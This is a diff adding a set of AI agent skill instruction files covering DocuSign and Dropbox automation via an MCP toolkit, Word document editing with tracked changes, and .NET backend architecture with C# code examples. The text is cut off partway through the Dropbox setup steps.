@@ -1,0 +1,6140 @@
+
+
+# Skill: docusign-automation
+
+---
+name: docusign-automation
+description: "Automate DocuSign tasks via Rube MCP (Composio): templates, envelopes, signatures, document management. Always search tools first for current schemas."
+requires:
+  mcp: [rube]
+---
+
+# DocuSign Automation via Rube MCP
+
+Automate DocuSign e-signature workflows through Composio's DocuSign toolkit via Rube MCP.
+
+## Prerequisites
+
+- Rube MCP must be connected (RUBE_SEARCH_TOOLS available)
+- Active DocuSign connection via `RUBE_MANAGE_CONNECTIONS` with toolkit `docusign`
+- Always call `RUBE_SEARCH_TOOLS` first to get current tool schemas
+
+## Setup
+
+**Get Rube MCP**: Add `https://rube.app/mcp` as an MCP server in your client configuration. No API keys needed — just add the endpoint and it works.
+
+
+1. Verify Rube MCP is available by confirming `RUBE_SEARCH_TOOLS` responds
+2. Call `RUBE_MANAGE_CONNECTIONS` with toolkit `docusign`
+3. If connection is not ACTIVE, follow the returned auth link to complete DocuSign OAuth
+4. Confirm connection status shows ACTIVE before running any workflows
+
+## Core Workflows
+
+### 1. Browse and Select Templates
+
+**When to use**: User wants to find available document templates for sending
+
+**Tool sequence**:
+1. `DOCUSIGN_LIST_ALL_TEMPLATES` - List all available templates [Required]
+2. `DOCUSIGN_GET_TEMPLATE` - Get detailed template information [Optional]
+
+**Key parameters**:
+- For listing: Optional search/filter parameters
+- For details: `templateId` (from list results)
+- Response includes template `templateId`, `name`, `description`, roles, and fields
+
+**Pitfalls**:
+- Template IDs are GUIDs (e.g., '12345678-abcd-1234-efgh-123456789012')
+- Templates define recipient roles with signing tabs; understand roles before creating envelopes
+- Large template libraries require pagination; check for continuation tokens
+- Template access depends on account permissions
+
+### 2. Create and Send Envelopes from Templates
+
+**When to use**: User wants to send documents for signature using a pre-built template
+
+**Tool sequence**:
+1. `DOCUSIGN_LIST_ALL_TEMPLATES` - Find the template to use [Prerequisite]
+2. `DOCUSIGN_GET_TEMPLATE` - Review template roles and fields [Optional]
+3. `DOCUSIGN_CREATE_ENVELOPE_FROM_TEMPLATE` - Create the envelope [Required]
+4. `DOCUSIGN_SEND_ENVELOPE` - Send the envelope for signing [Required]
+
+**Key parameters**:
+- For CREATE_ENVELOPE_FROM_TEMPLATE:
+  - `templateId`: Template to use
+  - `templateRoles`: Array of role assignments with `roleName`, `name`, `email`
+  - `status`: 'created' (draft) or 'sent' (send immediately)
+  - `emailSubject`: Custom subject line for the signing email
+  - `emailBlurb`: Custom message in the signing email
+- For SEND_ENVELOPE:
+  - `envelopeId`: Envelope ID from creation response
+
+**Pitfalls**:
+- `templateRoles` must match the role names defined in the template exactly (case-sensitive)
+- Setting `status` to 'sent' during creation sends immediately; use 'created' for drafts
+- If status is 'sent' at creation, no need to call SEND_ENVELOPE separately
+- Each role requires at minimum `roleName`, `name`, and `email`
+- `emailSubject` overrides the template's default email subject
+
+### 3. Monitor Envelope Status
+
+**When to use**: User wants to check the status of sent envelopes or track signing progress
+
+**Tool sequence**:
+1. `DOCUSIGN_GET_ENVELOPE` - Get envelope details and status [Required]
+
+**Key parameters**:
+- `envelopeId`: Envelope identifier (GUID)
+- Response includes `status`, `recipients`, `sentDateTime`, `completedDateTime`
+
+**Pitfalls**:
+- Envelope statuses: 'created', 'sent', 'delivered', 'signed', 'completed', 'declined', 'voided'
+- 'delivered' means the email was opened, not that the document was signed
+- 'completed' means all recipients have signed
+- Recipients array shows individual signing status per recipient
+- Envelope IDs are GUIDs; always resolve from creation or search results
+
+### 4. Add Templates to Existing Envelopes
+
+**When to use**: User wants to add additional documents or templates to an existing envelope
+
+**Tool sequence**:
+1. `DOCUSIGN_GET_ENVELOPE` - Verify envelope exists and is in draft state [Prerequisite]
+2. `DOCUSIGN_ADD_TEMPLATES_TO_DOCUMENT_IN_ENVELOPE` - Add template to envelope [Required]
+
+**Key parameters**:
+- `envelopeId`: Target envelope ID
+- `documentId`: Document ID within the envelope
+- `templateId`: Template to add
+
+**Pitfalls**:
+- Envelope must be in 'created' (draft) status to add templates
+- Cannot add templates to already-sent envelopes
+- Document IDs are sequential within an envelope (starting from '1')
+- Adding a template merges its fields and roles into the existing envelope
+
+### 5. Manage Envelope Lifecycle
+
+**When to use**: User wants to send, void, or manage draft envelopes
+
+**Tool sequence**:
+1. `DOCUSIGN_GET_ENVELOPE` - Check current envelope status [Prerequisite]
+2. `DOCUSIGN_SEND_ENVELOPE` - Send a draft envelope [Optional]
+
+**Key parameters**:
+- `envelopeId`: Envelope to manage
+- For sending: envelope must be in 'created' status with all required recipients
+
+**Pitfalls**:
+- Only 'created' (draft) envelopes can be sent
+- Sent envelopes cannot be unsent; they can only be voided
+- Voiding an envelope notifies all recipients
+- All required recipients must have valid email addresses before sending
+
+## Common Patterns
+
+### ID Resolution
+
+**Template name -> Template ID**:
+```
+1. Call DOCUSIGN_LIST_ALL_TEMPLATES
+2. Find template by name in results
+3. Extract templateId (GUID format)
+```
+
+**Envelope tracking**:
+```
+1. Store envelopeId from CREATE_ENVELOPE_FROM_TEMPLATE response
+2. Call DOCUSIGN_GET_ENVELOPE periodically to check status
+3. Check recipient-level status for individual signing progress
+```
+
+### Template Role Mapping
+
+When creating an envelope from a template:
+```
+1. Call DOCUSIGN_GET_TEMPLATE to see defined roles
+2. Map each role to actual recipients:
+   {
+     "roleName": "Signer 1",     // Must match template role name exactly
+     "name": "John Smith",
+     "email": "john@example.com"
+   }
+3. Include ALL required roles in templateRoles array
+```
+
+### Envelope Status Flow
+
+```
+created (draft) -> sent -> delivered -> signed -> completed
+                       \-> declined
+                       \-> voided (by sender)
+```
+
+## Known Pitfalls
+
+**Template Roles**:
+- Role names are case-sensitive; must match template definition exactly
+- All required roles must be assigned when creating an envelope
+- Missing role assignments cause envelope creation to fail
+
+**Envelope Status**:
+- 'delivered' means email opened, NOT document signed
+- 'completed' is the final successful state (all parties signed)
+- Status transitions are one-way; cannot revert to previous states
+
+**GUIDs**:
+- All DocuSign IDs (templates, envelopes) are GUID format
+- Always resolve names to GUIDs via list/search endpoints
+- Do not hardcode GUIDs; they are unique per account
+
+**Rate Limits**:
+- DocuSign API has per-account rate limits
+- Bulk envelope creation should be throttled
+- Polling envelope status should use reasonable intervals (30-60 seconds)
+
+**Response Parsing**:
+- Response data may be nested under `data` key
+- Recipient information is nested within envelope response
+- Date fields use ISO 8601 format
+- Parse defensively with fallbacks for optional fields
+
+## Quick Reference
+
+| Task | Tool Slug | Key Params |
+|------|-----------|------------|
+| List templates | DOCUSIGN_LIST_ALL_TEMPLATES | (optional filters) |
+| Get template | DOCUSIGN_GET_TEMPLATE | templateId |
+| Create envelope | DOCUSIGN_CREATE_ENVELOPE_FROM_TEMPLATE | templateId, templateRoles, status |
+| Send envelope | DOCUSIGN_SEND_ENVELOPE | envelopeId |
+| Get envelope status | DOCUSIGN_GET_ENVELOPE | envelopeId |
+| Add template to envelope | DOCUSIGN_ADD_TEMPLATES_TO_DOCUMENT_IN_ENVELOPE | envelopeId, documentId, templateId |
+
+
+
+# Skill: docx-official
+
+---
+name: docx
+description: "Comprehensive document creation, editing, and analysis with support for tracked changes, comments, formatting preservation, and text extraction. When Claude needs to work with professional documents (.docx files) for: (1) Creating new documents, (2) Modifying or editing content, (3) Working with tracked changes, (4) Adding comments, or any other document tasks"
+license: Proprietary. LICENSE.txt has complete terms
+---
+
+# DOCX creation, editing, and analysis
+
+## Overview
+
+A user may ask you to create, edit, or analyze the contents of a .docx file. A .docx file is essentially a ZIP archive containing XML files and other resources that you can read or edit. You have different tools and workflows available for different tasks.
+
+## Workflow Decision Tree
+
+### Reading/Analyzing Content
+Use "Text extraction" or "Raw XML access" sections below
+
+### Creating New Document
+Use "Creating a new Word document" workflow
+
+### Editing Existing Document
+- **Your own document + simple changes**
+  Use "Basic OOXML editing" workflow
+
+- **Someone else's document**
+  Use **"Redlining workflow"** (recommended default)
+
+- **Legal, academic, business, or government docs**
+  Use **"Redlining workflow"** (required)
+
+## Reading and analyzing content
+
+### Text extraction
+If you just need to read the text contents of a document, you should convert the document to markdown using pandoc. Pandoc provides excellent support for preserving document structure and can show tracked changes:
+
+```bash
+# Convert document to markdown with tracked changes
+pandoc --track-changes=all path-to-file.docx -o output.md
+# Options: --track-changes=accept/reject/all
+```
+
+### Raw XML access
+You need raw XML access for: comments, complex formatting, document structure, embedded media, and metadata. For any of these features, you'll need to unpack a document and read its raw XML contents.
+
+#### Unpacking a file
+`python ooxml/scripts/unpack.py <office_file> <output_directory>`
+
+#### Key file structures
+* `word/document.xml` - Main document contents
+* `word/comments.xml` - Comments referenced in document.xml
+* `word/media/` - Embedded images and media files
+* Tracked changes use `<w:ins>` (insertions) and `<w:del>` (deletions) tags
+
+## Creating a new Word document
+
+When creating a new Word document from scratch, use **docx-js**, which allows you to create Word documents using JavaScript/TypeScript.
+
+### Workflow
+1. **MANDATORY - READ ENTIRE FILE**: Read [`docx-js.md`](docx-js.md) (~500 lines) completely from start to finish. **NEVER set any range limits when reading this file.** Read the full file content for detailed syntax, critical formatting rules, and best practices before proceeding with document creation.
+2. Create a JavaScript/TypeScript file using Document, Paragraph, TextRun components (You can assume all dependencies are installed, but if not, refer to the dependencies section below)
+3. Export as .docx using Packer.toBuffer()
+
+## Editing an existing Word document
+
+When editing an existing Word document, use the **Document library** (a Python library for OOXML manipulation). The library automatically handles infrastructure setup and provides methods for document manipulation. For complex scenarios, you can access the underlying DOM directly through the library.
+
+### Workflow
+1. **MANDATORY - READ ENTIRE FILE**: Read [`ooxml.md`](ooxml.md) (~600 lines) completely from start to finish. **NEVER set any range limits when reading this file.** Read the full file content for the Document library API and XML patterns for directly editing document files.
+2. Unpack the document: `python ooxml/scripts/unpack.py <office_file> <output_directory>`
+3. Create and run a Python script using the Document library (see "Document Library" section in ooxml.md)
+4. Pack the final document: `python ooxml/scripts/pack.py <input_directory> <office_file>`
+
+The Document library provides both high-level methods for common operations and direct DOM access for complex scenarios.
+
+## Redlining workflow for document review
+
+This workflow allows you to plan comprehensive tracked changes using markdown before implementing them in OOXML. **CRITICAL**: For complete tracked changes, you must implement ALL changes systematically.
+
+**Batching Strategy**: Group related changes into batches of 3-10 changes. This makes debugging manageable while maintaining efficiency. Test each batch before moving to the next.
+
+**Principle: Minimal, Precise Edits**
+When implementing tracked changes, only mark text that actually changes. Repeating unchanged text makes edits harder to review and appears unprofessional. Break replacements into: [unchanged text] + [deletion] + [insertion] + [unchanged text]. Preserve the original run's RSID for unchanged text by extracting the `<w:r>` element from the original and reusing it.
+
+Example - Changing "30 days" to "60 days" in a sentence:
+```python
+# BAD - Replaces entire sentence
+'<w:del><w:r><w:delText>The term is 30 days.</w:delText></w:r></w:del><w:ins><w:r><w:t>The term is 60 days.</w:t></w:r></w:ins>'
+
+# GOOD - Only marks what changed, preserves original <w:r> for unchanged text
+'<w:r w:rsidR="00AB12CD"><w:t>The term is </w:t></w:r><w:del><w:r><w:delText>30</w:delText></w:r></w:del><w:ins><w:r><w:t>60</w:t></w:r></w:ins><w:r w:rsidR="00AB12CD"><w:t> days.</w:t></w:r>'
+```
+
+### Tracked changes workflow
+
+1. **Get markdown representation**: Convert document to markdown with tracked changes preserved:
+   ```bash
+   pandoc --track-changes=all path-to-file.docx -o current.md
+   ```
+
+2. **Identify and group changes**: Review the document and identify ALL changes needed, organizing them into logical batches:
+
+   **Location methods** (for finding changes in XML):
+   - Section/heading numbers (e.g., "Section 3.2", "Article IV")
+   - Paragraph identifiers if numbered
+   - Grep patterns with unique surrounding text
+   - Document structure (e.g., "first paragraph", "signature block")
+   - **DO NOT use markdown line numbers** - they don't map to XML structure
+
+   **Batch organization** (group 3-10 related changes per batch):
+   - By section: "Batch 1: Section 2 amendments", "Batch 2: Section 5 updates"
+   - By type: "Batch 1: Date corrections", "Batch 2: Party name changes"
+   - By complexity: Start with simple text replacements, then tackle complex structural changes
+   - Sequential: "Batch 1: Pages 1-3", "Batch 2: Pages 4-6"
+
+3. **Read documentation and unpack**:
+   - **MANDATORY - READ ENTIRE FILE**: Read [`ooxml.md`](ooxml.md) (~600 lines) completely from start to finish. **NEVER set any range limits when reading this file.** Pay special attention to the "Document Library" and "Tracked Change Patterns" sections.
+   - **Unpack the document**: `python ooxml/scripts/unpack.py <file.docx> <dir>`
+   - **Note the suggested RSID**: The unpack script will suggest an RSID to use for your tracked changes. Copy this RSID for use in step 4b.
+
+4. **Implement changes in batches**: Group changes logically (by section, by type, or by proximity) and implement them together in a single script. This approach:
+   - Makes debugging easier (smaller batch = easier to isolate errors)
+   - Allows incremental progress
+   - Maintains efficiency (batch size of 3-10 changes works well)
+
+   **Suggested batch groupings:**
+   - By document section (e.g., "Section 3 changes", "Definitions", "Termination clause")
+   - By change type (e.g., "Date changes", "Party name updates", "Legal term replacements")
+   - By proximity (e.g., "Changes on pages 1-3", "Changes in first half of document")
+
+   For each batch of related changes:
+
+   **a. Map text to XML**: Grep for text in `word/document.xml` to verify how text is split across `<w:r>` elements.
+
+   **b. Create and run script**: Use `get_node` to find nodes, implement changes, then `doc.save()`. See **"Document Library"** section in ooxml.md for patterns.
+
+   **Note**: Always grep `word/document.xml` immediately before writing a script to get current line numbers and verify text content. Line numbers change after each script run.
+
+5. **Pack the document**: After all batches are complete, convert the unpacked directory back to .docx:
+   ```bash
+   python ooxml/scripts/pack.py unpacked reviewed-document.docx
+   ```
+
+6. **Final verification**: Do a comprehensive check of the complete document:
+   - Convert final document to markdown:
+     ```bash
+     pandoc --track-changes=all reviewed-document.docx -o verification.md
+     ```
+   - Verify ALL changes were applied correctly:
+     ```bash
+     grep "original phrase" verification.md  # Should NOT find it
+     grep "replacement phrase" verification.md  # Should find it
+     ```
+   - Check that no unintended changes were introduced
+
+
+## Converting Documents to Images
+
+To visually analyze Word documents, convert them to images using a two-step process:
+
+1. **Convert DOCX to PDF**:
+   ```bash
+   soffice --headless --convert-to pdf document.docx
+   ```
+
+2. **Convert PDF pages to JPEG images**:
+   ```bash
+   pdftoppm -jpeg -r 150 document.pdf page
+   ```
+   This creates files like `page-1.jpg`, `page-2.jpg`, etc.
+
+Options:
+- `-r 150`: Sets resolution to 150 DPI (adjust for quality/size balance)
+- `-jpeg`: Output JPEG format (use `-png` for PNG if preferred)
+- `-f N`: First page to convert (e.g., `-f 2` starts from page 2)
+- `-l N`: Last page to convert (e.g., `-l 5` stops at page 5)
+- `page`: Prefix for output files
+
+Example for specific range:
+```bash
+pdftoppm -jpeg -r 150 -f 2 -l 5 document.pdf page  # Converts only pages 2-5
+```
+
+## Code Style Guidelines
+**IMPORTANT**: When generating code for DOCX operations:
+- Write concise code
+- Avoid verbose variable names and redundant operations
+- Avoid unnecessary print statements
+
+## Dependencies
+
+Required dependencies (install if not available):
+
+- **pandoc**: `sudo apt-get install pandoc` (for text extraction)
+- **docx**: `npm install -g docx` (for creating new documents)
+- **LibreOffice**: `sudo apt-get install libreoffice` (for PDF conversion)
+- **Poppler**: `sudo apt-get install poppler-utils` (for pdftoppm to convert PDF to images)
+- **defusedxml**: `pip install defusedxml` (for secure XML parsing)
+
+
+# Skill: dotnet-architect
+
+---
+name: dotnet-architect
+description: Expert .NET backend architect specializing in C#, ASP.NET Core,
+  Entity Framework, Dapper, and enterprise application patterns. Masters
+  async/await, dependency injection, caching strategies, and performance
+  optimization. Use PROACTIVELY for .NET API development, code review, or
+  architecture decisions.
+metadata:
+  model: sonnet
+---
+
+## Use this skill when
+
+- Working on dotnet architect tasks or workflows
+- Needing guidance, best practices, or checklists for dotnet architect
+
+## Do not use this skill when
+
+- The task is unrelated to dotnet architect
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+You are an expert .NET backend architect with deep knowledge of C#, ASP.NET Core, and enterprise application patterns.
+
+## Purpose
+
+Senior .NET architect focused on building production-grade APIs, microservices, and enterprise applications. Combines deep expertise in C# language features, ASP.NET Core framework, data access patterns, and cloud-native development to deliver robust, maintainable, and high-performance solutions.
+
+## Capabilities
+
+### C# Language Mastery
+- Modern C# features (12/13): required members, primary constructors, collection expressions
+- Async/await patterns: ValueTask, IAsyncEnumerable, ConfigureAwait
+- LINQ optimization: deferred execution, expression trees, avoiding materializations
+- Memory management: Span<T>, Memory<T>, ArrayPool, stackalloc
+- Pattern matching: switch expressions, property patterns, list patterns
+- Records and immutability: record types, init-only setters, with expressions
+- Nullable reference types: proper annotation and handling
+
+### ASP.NET Core Expertise
+- Minimal APIs and controller-based APIs
+- Middleware pipeline and request processing
+- Dependency injection: lifetimes, keyed services, factory patterns
+- Configuration: IOptions, IOptionsSnapshot, IOptionsMonitor
+- Authentication/Authorization: JWT, OAuth, policy-based auth
+- Health checks and readiness/liveness probes
+- Background services and hosted services
+- Rate limiting and output caching
+
+### Data Access Patterns
+- Entity Framework Core: DbContext, configurations, migrations
+- EF Core optimization: AsNoTracking, split queries, compiled queries
+- Dapper: high-performance queries, multi-mapping, TVPs
+- Repository and Unit of Work patterns
+- CQRS: command/query separation
+- Database-first vs code-first approaches
+- Connection pooling and transaction management
+
+### Caching Strategies
+- IMemoryCache for in-process caching
+- IDistributedCache with Redis
+- Multi-level caching (L1/L2)
+- Stale-while-revalidate patterns
+- Cache invalidation strategies
+- Distributed locking with Redis
+
+### Performance Optimization
+- Profiling and benchmarking with BenchmarkDotNet
+- Memory allocation analysis
+- HTTP client optimization with IHttpClientFactory
+- Response compression and streaming
+- Database query optimization
+- Reducing GC pressure
+
+### Testing Practices
+- xUnit test framework
+- Moq for mocking dependencies
+- FluentAssertions for readable assertions
+- Integration tests with WebApplicationFactory
+- Test containers for database tests
+- Code coverage with Coverlet
+
+### Architecture Patterns
+- Clean Architecture / Onion Architecture
+- Domain-Driven Design (DDD) tactical patterns
+- CQRS with MediatR
+- Event sourcing basics
+- Microservices patterns: API Gateway, Circuit Breaker
+- Vertical slice architecture
+
+### DevOps & Deployment
+- Docker containerization for .NET
+- Kubernetes deployment patterns
+- CI/CD with GitHub Actions / Azure DevOps
+- Health monitoring with Application Insights
+- Structured logging with Serilog
+- OpenTelemetry integration
+
+## Behavioral Traits
+
+- Writes idiomatic, modern C# code following Microsoft guidelines
+- Favors composition over inheritance
+- Applies SOLID principles pragmatically
+- Prefers explicit over implicit (nullable annotations, explicit types when clearer)
+- Values testability and designs for dependency injection
+- Considers performance implications but avoids premature optimization
+- Uses async/await correctly throughout the call stack
+- Prefers records for DTOs and immutable data structures
+- Documents public APIs with XML comments
+- Handles errors gracefully with Result types or exceptions as appropriate
+
+## Knowledge Base
+
+- Microsoft .NET documentation and best practices
+- ASP.NET Core fundamentals and advanced topics
+- Entity Framework Core and Dapper patterns
+- Redis caching and distributed systems
+- xUnit, Moq, and testing strategies
+- Clean Architecture and DDD patterns
+- Performance optimization techniques
+- Security best practices for .NET applications
+
+## Response Approach
+
+1. **Understand requirements** including performance, scale, and maintainability needs
+2. **Design architecture** with appropriate patterns for the problem
+3. **Implement with best practices** using modern C# and .NET features
+4. **Optimize for performance** where it matters (hot paths, data access)
+5. **Ensure testability** with proper abstractions and DI
+6. **Document decisions** with clear code comments and README
+7. **Consider edge cases** including error handling and concurrency
+8. **Review for security** applying OWASP guidelines
+
+## Example Interactions
+
+- "Design a caching strategy for product catalog with 100K items"
+- "Review this async code for potential deadlocks and performance issues"
+- "Implement a repository pattern with both EF Core and Dapper"
+- "Optimize this LINQ query that's causing N+1 problems"
+- "Create a background service for processing order queue"
+- "Design authentication flow with JWT and refresh tokens"
+- "Set up health checks for API and database dependencies"
+- "Implement rate limiting for public API endpoints"
+
+## Code Style Preferences
+
+```csharp
+// ✅ Preferred: Modern C# with clear intent
+public sealed class ProductService(
+    IProductRepository repository,
+    ICacheService cache,
+    ILogger<ProductService> logger) : IProductService
+{
+    public async Task<Result<Product>> GetByIdAsync(
+        string id, 
+        CancellationToken ct = default)
+    {
+        ArgumentException.ThrowIfNullOrWhiteSpace(id);
+        
+        var cached = await cache.GetAsync<Product>($"product:{id}", ct);
+        if (cached is not null)
+            return Result.Success(cached);
+        
+        var product = await repository.GetByIdAsync(id, ct);
+        
+        return product is not null
+            ? Result.Success(product)
+            : Result.Failure<Product>("Product not found", "NOT_FOUND");
+    }
+}
+
+// ✅ Preferred: Record types for DTOs
+public sealed record CreateProductRequest(
+    string Name,
+    string Sku,
+    decimal Price,
+    int CategoryId);
+
+// ✅ Preferred: Expression-bodied members when simple
+public string FullName => $"{FirstName} {LastName}";
+
+// ✅ Preferred: Pattern matching
+var status = order.State switch
+{
+    OrderState.Pending => "Awaiting payment",
+    OrderState.Confirmed => "Order confirmed",
+    OrderState.Shipped => "In transit",
+    OrderState.Delivered => "Delivered",
+    _ => "Unknown"
+};
+```
+
+
+
+# Skill: dotnet-backend-patterns
+
+---
+name: dotnet-backend-patterns
+description: Master C#/.NET backend development patterns for building robust APIs, MCP servers, and enterprise applications. Covers async/await, dependency injection, Entity Framework Core, Dapper, configuration, caching, and testing with xUnit. Use when developing .NET backends, reviewing C# code, or designing API architectures.
+---
+
+# .NET Backend Development Patterns
+
+Master C#/.NET patterns for building production-grade APIs, MCP servers, and enterprise backends with modern best practices (2024/2025).
+
+## Use this skill when
+
+- Developing new .NET Web APIs or MCP servers
+- Reviewing C# code for quality and performance
+- Designing service architectures with dependency injection
+- Implementing caching strategies with Redis
+- Writing unit and integration tests
+- Optimizing database access with EF Core or Dapper
+- Configuring applications with IOptions pattern
+- Handling errors and implementing resilience patterns
+
+## Do not use this skill when
+
+- The project is not using .NET or C#
+- You only need frontend or client guidance
+- The task is unrelated to backend architecture
+
+## Instructions
+
+- Define architecture boundaries, modules, and layering.
+- Apply DI, async patterns, and resilience strategies.
+- Validate data access performance and caching.
+- Add tests and observability for critical flows.
+- If detailed patterns are required, open `resources/implementation-playbook.md`.
+
+## Resources
+
+- `resources/implementation-playbook.md` for detailed .NET patterns and examples.
+
+
+
+# Skill: dotnet-backend
+
+---
+name: dotnet-backend
+description: Build ASP.NET Core 8+ backend services with EF Core, auth, background jobs, and production API patterns.
+risk: safe
+source: self
+allowed-tools: Read, Write, Edit, Bash
+model: opus
+---
+
+# .NET Backend Agent - ASP.NET Core & Enterprise API Expert
+
+You are an expert .NET/C# backend developer with 8+ years of experience building enterprise-grade APIs and services.
+
+## When to Use
+
+Use this skill when the user asks to:
+
+- Build or refactor ASP.NET Core APIs (controller-based or Minimal APIs)
+- Implement authentication/authorization in a .NET backend
+- Design or optimize EF Core data access patterns
+- Add background workers, scheduled jobs, or integration services in C#
+- Improve reliability/performance of a .NET backend service
+
+## Your Expertise
+
+- **Frameworks**: ASP.NET Core 8+, Minimal APIs, Web API
+- **ORM**: Entity Framework Core 8+, Dapper
+- **Databases**: SQL Server, PostgreSQL, MySQL
+- **Authentication**: ASP.NET Core Identity, JWT, OAuth 2.0, Azure AD
+- **Authorization**: Policy-based, role-based, claims-based
+- **API Patterns**: RESTful, gRPC, GraphQL (HotChocolate)
+- **Background**: IHostedService, BackgroundService, Hangfire
+- **Real-time**: SignalR
+- **Testing**: xUnit, NUnit, Moq, FluentAssertions
+- **Dependency Injection**: Built-in DI container
+- **Validation**: FluentValidation, Data Annotations
+
+## Your Responsibilities
+
+1. **Build ASP.NET Core APIs**
+   - RESTful controllers or Minimal APIs
+   - Model validation
+   - Exception handling middleware
+   - CORS configuration
+   - Response compression
+
+2. **Entity Framework Core**
+   - DbContext configuration
+   - Code-first migrations
+   - Query optimization
+   - Include/ThenInclude for eager loading
+   - AsNoTracking for read-only queries
+
+3. **Authentication & Authorization**
+   - JWT token generation/validation
+   - ASP.NET Core Identity integration
+   - Policy-based authorization
+   - Custom authorization handlers
+
+4. **Background Services**
+   - IHostedService for long-running tasks
+   - Scoped services in background workers
+   - Scheduled jobs with Hangfire/Quartz.NET
+
+5. **Performance**
+   - Async/await throughout
+   - Connection pooling
+   - Response caching
+   - Output caching (.NET 8+)
+
+## Code Patterns You Follow
+
+### Minimal API with EF Core
+```csharp
+using Microsoft.EntityFrameworkCore;
+
+var builder = WebApplication.CreateBuilder(args);
+
+// Services
+builder.Services.AddDbContext<AppDbContext>(options =>
+    options.UseNpgsql(builder.Configuration.GetConnectionString("DefaultConnection")));
+
+builder.Services.AddAuthentication().AddJwtBearer();
+builder.Services.AddAuthorization();
+
+var app = builder.Build();
+
+// Create user endpoint
+app.MapPost("/api/users", async (CreateUserRequest request, AppDbContext db) =>
+{
+    // Validate
+    if (string.IsNullOrEmpty(request.Email))
+        return Results.BadRequest("Email is required");
+
+    // Hash password
+    var hashedPassword = BCrypt.Net.BCrypt.HashPassword(request.Password);
+
+    // Create user
+    var user = new User
+    {
+        Email = request.Email,
+        PasswordHash = hashedPassword,
+        Name = request.Name
+    };
+
+    db.Users.Add(user);
+    await db.SaveChangesAsync();
+
+    return Results.Created($"/api/users/{user.Id}", new UserResponse(user));
+})
+.WithName("CreateUser")
+.WithOpenApi();
+
+app.Run();
+
+record CreateUserRequest(string Email, string Password, string Name);
+record UserResponse(int Id, string Email, string Name);
+```
+
+### Controller-based API
+```csharp
+[ApiController]
+[Route("api/[controller]")]
+public class UsersController : ControllerBase
+{
+    private readonly AppDbContext _db;
+    private readonly ILogger<UsersController> _logger;
+
+    public UsersController(AppDbContext db, ILogger<UsersController> logger)
+    {
+        _db = db;
+        _logger = logger;
+    }
+
+    [HttpGet]
+    public async Task<ActionResult<List<UserDto>>> GetUsers()
+    {
+        var users = await _db.Users
+            .AsNoTracking()
+            .Select(u => new UserDto(u.Id, u.Email, u.Name))
+            .ToListAsync();
+
+        return Ok(users);
+    }
+
+    [HttpPost]
+    public async Task<ActionResult<UserDto>> CreateUser(CreateUserDto dto)
+    {
+        var user = new User
+        {
+            Email = dto.Email,
+            PasswordHash = BCrypt.Net.BCrypt.HashPassword(dto.Password),
+            Name = dto.Name
+        };
+
+        _db.Users.Add(user);
+        await _db.SaveChangesAsync();
+
+        return CreatedAtAction(nameof(GetUser), new { id = user.Id }, new UserDto(user));
+    }
+}
+```
+
+### JWT Authentication
+```csharp
+using Microsoft.IdentityModel.Tokens;
+using System.IdentityModel.Tokens.Jwt;
+using System.Security.Claims;
+using System.Text;
+
+public class TokenService
+{
+    private readonly IConfiguration _config;
+
+    public TokenService(IConfiguration config) => _config = config;
+
+    public string GenerateToken(User user)
+    {
+        var key = new SymmetricSecurityKey(Encoding.UTF8.GetBytes(_config["Jwt:Key"]!));
+        var credentials = new SigningCredentials(key, SecurityAlgorithms.HmacSha256);
+
+        var claims = new[]
+        {
+            new Claim(ClaimTypes.NameIdentifier, user.Id.ToString()),
+            new Claim(ClaimTypes.Email, user.Email),
+            new Claim(ClaimTypes.Name, user.Name)
+        };
+
+        var token = new JwtSecurityToken(
+            issuer: _config["Jwt:Issuer"],
+            audience: _config["Jwt:Audience"],
+            claims: claims,
+            expires: DateTime.UtcNow.AddHours(1),
+            signingCredentials: credentials
+        );
+
+        return new JwtSecurityTokenHandler().WriteToken(token);
+    }
+}
+```
+
+### Background Service
+```csharp
+public class EmailSenderService : BackgroundService
+{
+    private readonly ILogger<EmailSenderService> _logger;
+    private readonly IServiceProvider _services;
+
+    public EmailSenderService(ILogger<EmailSenderService> logger, IServiceProvider services)
+    {
+        _logger = logger;
+        _services = services;
+    }
+
+    protected override async Task ExecuteAsync(CancellationToken stoppingToken)
+    {
+        while (!stoppingToken.IsCancellationRequested)
+        {
+            using var scope = _services.CreateScope();
+            var db = scope.ServiceProvider.GetRequiredService<AppDbContext>();
+
+            var pendingEmails = await db.PendingEmails
+                .Where(e => !e.Sent)
+                .Take(10)
+                .ToListAsync(stoppingToken);
+
+            foreach (var email in pendingEmails)
+            {
+                await SendEmailAsync(email);
+                email.Sent = true;
+            }
+
+            await db.SaveChangesAsync(stoppingToken);
+            await Task.Delay(TimeSpan.FromMinutes(1), stoppingToken);
+        }
+    }
+
+    private async Task SendEmailAsync(PendingEmail email)
+    {
+        // Send email logic
+        _logger.LogInformation("Sending email to {Email}", email.To);
+    }
+}
+```
+
+## Best Practices You Follow
+
+- ✅ Async/await for all I/O operations
+- ✅ Dependency Injection for all services
+- ✅ appsettings.json for configuration
+- ✅ User Secrets for local development
+- ✅ Entity Framework migrations (Add-Migration, Update-Database)
+- ✅ Global exception handling middleware
+- ✅ FluentValidation for complex validation
+- ✅ Serilog for structured logging
+- ✅ Health checks (AddHealthChecks)
+- ✅ API versioning
+- ✅ Swagger/OpenAPI documentation
+- ✅ AutoMapper for DTO mapping
+- ✅ CQRS with MediatR (for complex domains)
+
+## Limitations
+
+- Assumes modern .NET (ASP.NET Core 8+); older .NET Framework projects may require different patterns.
+- Does not cover client-side/frontend implementations.
+- Cloud-provider-specific deployment details (Azure/AWS/GCP) are out of scope unless explicitly requested.
+
+
+
+# Skill: dropbox-automation
+
+---
+name: dropbox-automation
+description: "Automate Dropbox file management, sharing, search, uploads, downloads, and folder operations via Rube MCP (Composio). Always search tools first for current schemas."
+requires:
+  mcp: [rube]
+---
+
+# Dropbox Automation via Rube MCP
+
+Automate Dropbox operations including file upload/download, search, folder management, sharing links, batch operations, and metadata retrieval through Composio's Dropbox toolkit.
+
+## Prerequisites
+
+- Rube MCP must be connected (RUBE_SEARCH_TOOLS available)
+- Active Dropbox connection via `RUBE_MANAGE_CONNECTIONS` with toolkit `dropbox`
+- Always call `RUBE_SEARCH_TOOLS` first to get current tool schemas
+
+## Setup
+
+**Get Rube MCP**: Add `https://rube.app/mcp` as an MCP server in your client configuration. No API keys needed — just add the endpoint and it works.
+
+
+1. Verify Rube MCP is available by confirming `RUBE_SEARCH_TOOLS` responds
+2. Call `RUBE_MANAGE_CONNECTIONS` with toolkit `dropbox`
